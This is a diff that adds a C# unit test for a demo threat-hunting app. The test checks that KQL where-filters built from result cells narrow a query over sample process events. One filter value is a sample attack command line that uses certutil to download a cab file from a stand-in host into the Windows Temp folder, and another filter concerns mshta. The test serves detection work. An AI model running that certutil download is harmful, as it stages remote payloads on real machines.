@@ -49,4 +49,23 @@ public sealed class DemoHuntsTests
             StringAssert.Contains(DemoTenant.SampleHunt, column!["name"]!.GetValue<string>(), StringComparison.Ordinal);
         }
     }
+
+    [TestMethod]
+    public void The_where_lines_the_app_writes_from_a_cell_narrow_the_answer_and_others_are_ignored()
+    {
+        Assert.HasCount(2000, Rows(DemoHunts.ProcessQuery));
+        string certutil = KqlFilter.Where("FileName", "String", "certutil.exe", keep: true)!;
+        string notMshta = KqlFilter.Where("InitiatingProcessFileName", "String", "mshta.exe", keep: false)!;
+        string first = Rows(DemoHunts.ProcessQuery)[0]!["Timestamp"]!.GetValue<string>();
+
+        Assert.HasCount(286, Rows(DemoHunts.ProcessQuery + "\n" + certutil));
+        Assert.HasCount(1500, Rows(DemoHunts.ProcessQuery + "\n" + notMshta));
+        Assert.HasCount(1, Rows(DemoHunts.ProcessQuery + "\n" + KqlFilter.Where("Timestamp", "DateTime", first, keep: true)));
+        Assert.HasCount(286, Rows(DemoHunts.ProcessQuery + "\n" + KqlFilter.Where("ProcessCommandLine", null, "certutil.exe -urlcache -split -f http://updates.contoso.example/agent.cab C:\\Windows\\Temp\\agent.cab", keep: true)));
+        Assert.IsEmpty(Rows(DemoHunts.ProcessQuery + "\n" + KqlFilter.Where("AccountName", "String", string.Empty, keep: true)));
+        Assert.HasCount(2000, Rows(DemoHunts.ProcessQuery + "\n" + KqlFilter.Where("AccountName", "String", string.Empty, keep: false)));
+        Assert.HasCount(2000, Rows(DemoHunts.ProcessQuery + "\n| where Nowhere == \"x\"\n| where FileName contains \"cert\"\n| where Timestamp == datetime(nonsense)"));
+    }
+
+    private static JsonArray Rows(string query) => DemoHunts.Answer(query, Morning)["results"]!.AsArray();
 }
